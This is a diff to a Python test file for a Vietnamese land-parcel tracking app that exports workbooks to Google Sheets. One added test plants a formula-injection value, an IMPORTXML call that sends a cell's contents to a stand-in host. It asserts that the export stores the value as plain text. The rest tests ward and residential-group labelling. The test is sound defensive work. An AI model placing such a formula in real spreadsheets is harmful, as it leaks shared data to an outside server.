@@ -198,6 +198,24 @@ def test_sheet_tu_cap_nhat_khi_so_doi_chi_dia_ban_da_co_sheet(may_khach, vao, db
     assert SDS.chay_mot_luot(app_thu) == {db.id: None}
 
 
+def test_sheet_chu_bang_dau_bang_la_o_chu(phien, db):
+    """BM-9: chữ '=…' của sổ (chủ, ghi chú, diện tích dạng chữ) và tên thôn do quản trị viên đặt vào xlsx tải lên Drive là Ô CHỮ (không
+    thẻ <f>) — Drive đổi xlsx thành Google Sheet giữ ô chữ là chữ, nên =IMPORTXML(…) không chạy trên Sheet người khác mở."""
+    import zipfile
+    r = phien.query(M.TheoDoiThua).filter_by(dia_ban_id=db.id, ma_to_thua='12_34').one()
+    r.gia_tri = {**r.gia_tri, 'Thông tin chủ': '=IMPORTXML("http://x.invalid/?q="&L2,"//a")', 'Ghi chú': '=1+1', 'Diện tích': '=2'}
+    phien.query(M.Thon).filter_by(dia_ban_id=db.id, ten='Thôn B').one().ten = '=Thôn B'
+    phien.commit()
+    nd = SDS.dung_xlsx(phien, db)
+    wb = openpyxl.load_workbook(io.BytesIO(nd))
+    o = {c.value: c.data_type for ws in wb.worksheets for hang in ws.iter_rows() for c in hang
+         if isinstance(c.value, str) and c.value.startswith('=')}
+    assert o == {'=IMPORTXML("http://x.invalid/?q="&L2,"//a")': 's', '=1+1': 's', '=2': 's', '=Thôn B': 's'}
+    with zipfile.ZipFile(io.BytesIO(nd)) as z:
+        assert not [n for n in z.namelist() if n.startswith('xl/worksheets/') and b'<f>' in z.read(n)]
+    assert '=Thôn B' in wb.sheetnames
+
+
 @pytest.mark.chi_python('Drive giả trong tiến trình (app.state.drive_kho)')
 def test_chia_se_theo_gmail_va_quyen(may_khach, vao, db, drive, app_thu):
     u = f'/api/v1/dia-ban/{db.id}/so-theo-doi'
@@ -235,3 +253,37 @@ def test_chua_noi_drive_hay_chua_co_so(may_khach, vao, db, phien):
     h = vao('xem2@gmail.com', quyen={trong.id: 'xem'})
     d = _doc(may_khach, h, trong.id)
     assert d['co_thon'] is False and d['tong'] == 0 and d['nhom_thon'] is None
+
+
+# ------------------------------------------------------------------------------------------------------------ phường: TDP (28/11/2026)
+def _thanh_phuong(phien, db):
+    db.cau_hinh = {**(db.cau_hinh or {}), 'dia_chi_2_cap': {'xa_moi': 'Phường Q', 'tinh_moi': 'Tỉnh T', 'xa_cu': []}}
+    phien.commit()
+
+
+def test_phuong_nhom_chua_gan_tdp_va_cau_loi(may_khach, vao, db, phien):
+    """Người dùng: "đơn vị hành chính là phường thì phải là tổ dân phố (TDP)" — nhóm chưa gán, câu lỗi theo cấp; xã giữ chữ thôn."""
+    _thanh_phuong(phien, db)
+    h = vao('xem@gmail.com', quyen={db.id: 'xem'})
+    d = _doc(may_khach, h, db.id, theo='thon')
+    assert [n['ten'] for n in d['nhom_thon']] == ['Thôn A', 'Thôn B', 'Chưa gán TDP']
+    assert [x['Mã tờ-thửa'] for x in _doc(may_khach, h, db.id, theo='thon', thon='Chưa gán TDP')['dong']] == ['9_9', '55_1']
+    assert _doc(may_khach, h, db.id, theo='thon_cu')['nhom_thon'][-1]['ten'] == 'Chưa gán thôn cũ'
+    assert _doc(may_khach, h, db.id, 422, thon='Thôn A')['loi'] == 'Chọn Xem theo TDP / thôn cũ trước khi chọn TDP.'
+    assert _doc(may_khach, h, db.id, 422, theo='thon', thon='Thôn C')['loi'] == 'Không có "Thôn C" trong danh sách TDP.'
+    assert TT.PhanThon(phien, db.id).nhom('', '', 'thon') == {'Chưa gán TDP': []}
+
+
+@pytest.mark.chi_python('Drive giả trong tiến trình (app.state.drive_kho)')
+def test_phuong_sheet_ghi_tdp_va_ca_phuong(may_khach, vao, db, drive, phien):
+    _thanh_phuong(phien, db)
+    xem = vao('xem@gmail.com', quyen={db.id: 'xem'})
+    assert may_khach.post(f'/api/v1/dia-ban/{db.id}/so-theo-doi/google-sheet', headers=xem).status_code == 200
+    (_, f), = drive.sheet()
+    assert f['name'] == 'Sổ theo dõi theo TDP — Xã Q'
+    b = _bang(f['du_lieu'])
+    assert list(b) == ['Tổng hợp', 'Thôn A', 'Thôn B', 'Chưa gán TDP']
+    tong = b['Tổng hợp']
+    assert tong[0][0] == 'SỔ THEO DÕI THEO TDP — XÃ Q'
+    assert 'nhiều TDP được tính cho mọi TDP có tờ đó' in tong[1][0]
+    assert ['TDP', *SDS.COT_TONG] in tong and any(x and x[0] == 'Cả phường (mỗi thửa một lần)' for x in tong)
